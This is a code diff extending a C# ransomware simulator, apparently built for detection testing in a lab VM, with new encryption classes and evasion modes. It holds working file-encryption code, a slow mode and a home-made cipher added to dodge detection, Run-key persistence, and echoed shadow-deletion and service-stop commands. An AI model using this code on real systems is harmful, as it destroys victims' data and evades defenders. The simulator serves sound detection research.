@@ -18,6 +18,18 @@
 //   MODE_FULL          whole file encrypted
 //   MODE_INTERMITTENT  every other 16-byte block (LockFile, BlackCat "dot pattern")
 //   MODE_HEADONLY      first 4 KB only (BlackCat "head only")
+// The three above write an encrypted copy and delete the original (class C of
+// Scaife et al., CryptoDrop). Two more classes and three evasion modes:
+//   MODE_CLASS_A       overwrite each file in place, then rename it
+//   MODE_CLASS_B       move to a temporary name, encrypt there, move back
+//   MODE_SLOW          one file every 1.5 s, to stay under burst detection
+//   MODE_CUSTOM        a home-made cipher, no cryptography library (PromptLock
+//                      uses SPECK instead of AES for the same reason)
+//   MODE_CHAIN         the whole story: a worker child process does the
+//                      encryption; the parent prints (never runs) service-stop
+//                      and recovery commands, sets a Run key and the wallpaper
+//                      value, looks up an AI service name, and writes and runs
+//                      a script that only prints a line
 using System;
 using System.Collections.Generic;
 using System.Diagnostics;
@@ -32,7 +44,7 @@ static class MalSightRansomSimulator
     const string Note = "README_MALSIGHT_RESTORE.txt";
     const int MaxFiles = 500;
 
-    static int Main()
+    static int Main(string[] args)
     {
         string profile = Environment.GetEnvironmentVariable("USERPROFILE");
         string marker = Path.Combine(profile, "Documents", Lab, "MALSIGHT_LAB.txt");
@@ -42,8 +54,26 @@ static class MalSightRansomSimulator
             return 1;
         }
 
+#if MODE_CHAIN
+        if (args.Length == 0)
+        {
+            foreach (string c in new string[] { "net stop VeeamBackupSvc", "net stop MSSQLSERVER", "sc stop VSS",
+                     "taskkill /f /im sqlservr.exe", "vssadmin delete shadows /all /quiet", "bcdedit /set {default} recoveryenabled no" })
+                Run("cmd.exe", "/c echo " + c);
+            try { System.Net.Dns.GetHostEntry("api.openai.com"); } catch (Exception) { }
+            string self = Process.GetCurrentProcess().MainModule.FileName;
+            string script = Path.Combine(profile, "Documents", Lab, "generated_step.ps1");
+            File.WriteAllText(script, "Write-Output 'MalSight lab: generated script, prints only'\r\n");
+            Run("powershell.exe", "-NoProfile -ExecutionPolicy Bypass -File \"" + script + "\"");
+            Run(self, "worker");
+            Microsoft.Win32.Registry.SetValue(@"HKEY_CURRENT_USER\Control Panel\Desktop", "Wallpaper", @"C:\malsight\note.bmp");
+            Microsoft.Win32.Registry.SetValue(@"HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run", "MalSightLabSim", self);
+            return 0;
+        }
+#elif !MODE_SLOW && !MODE_CLASS_A && !MODE_CLASS_B && !MODE_CUSTOM
         // T1490 as a command line only: echo prints the text, nothing is deleted.
         Run("cmd.exe", "/c echo vssadmin delete shadows /all /quiet");
+#endif
 
         byte[] key = new byte[32];
         using (RandomNumberGenerator rng = RandomNumberGenerator.Create()) rng.GetBytes(key);
@@ -63,11 +93,16 @@ static class MalSightRansomSimulator
                     string name = Path.GetFileName(file);
                     if (name == "MALSIGHT_LAB.txt" || name == Note || file.EndsWith(Extension)) continue;
                     try { Encrypt(file, key); done++; } catch (Exception) { }
+#if MODE_SLOW
+                    System.Threading.Thread.Sleep(1500);
+#endif
                 }
+#if !MODE_SLOW
                 File.WriteAllText(Path.Combine(folder, Note),
                     "MalSight ransomware SIMULATION in an isolated analysis VM.\r\n" +
                     "Your lab files were encrypted to test detection. Nothing real was harmed;\r\n" +
                     "the VM is reverted to a clean snapshot after this run.\r\n");
+#endif
             }
         }
         Console.WriteLine("Simulated encryption of " + done + " lab files.");
@@ -85,8 +120,17 @@ static class MalSightRansomSimulator
 
     static void Encrypt(string path, byte[] key)
     {
+#if MODE_CLASS_B
+        string moved = Path.Combine(Path.GetDirectoryName(path), Guid.NewGuid().ToString("N").Substring(0, 8) + ".tmp");
+        File.Move(path, moved);
+        string target = path; path = moved;
+#endif
         byte[] data = File.ReadAllBytes(path);
+#if MODE_CUSTOM
+        byte[] stream = CustomStream(key, data.Length);
+#else
         byte[] stream = KeyStream(key, data.Length);
+#endif
 #if MODE_INTERMITTENT
         for (int i = 0; i < data.Length; i++) if ((i / 16) % 2 == 0) data[i] ^= stream[i];
 #elif MODE_HEADONLY
@@ -94,8 +138,31 @@ static class MalSightRansomSimulator
 #else
         for (int i = 0; i < data.Length; i++) data[i] ^= stream[i];
 #endif
+#if MODE_CLASS_A || MODE_CLASS_B
+        using (FileStream s = new FileStream(path, FileMode.Open, FileAccess.Write)) s.Write(data, 0, data.Length);
+#endif
+#if MODE_CLASS_A
+        File.Move(path, path + Extension);
+#elif MODE_CLASS_B
+        File.Move(path, target + Extension);
+#else
         File.WriteAllBytes(path + Extension, data);
         File.Delete(path);
+#endif
+    }
+
+    // A hand-written xorshift stream: random-looking output without any
+    // cryptography library, so there is no crypto API call to detect.
+    static byte[] CustomStream(byte[] key, int length)
+    {
+        ulong a = BitConverter.ToUInt64(key, 0) | 1, b = BitConverter.ToUInt64(key, 8) | 1;
+        byte[] output = new byte[length];
+        for (int i = 0; i < length; i++)
+        {
+            ulong x = a; a = b; x ^= x << 23; b = x ^ b ^ (x >> 17) ^ (b >> 26);
+            output[i] = (byte)((a + b) >> 24);
+        }
+        return output;
     }
 
     // AES-256 in counter mode: encrypt successive counter blocks.
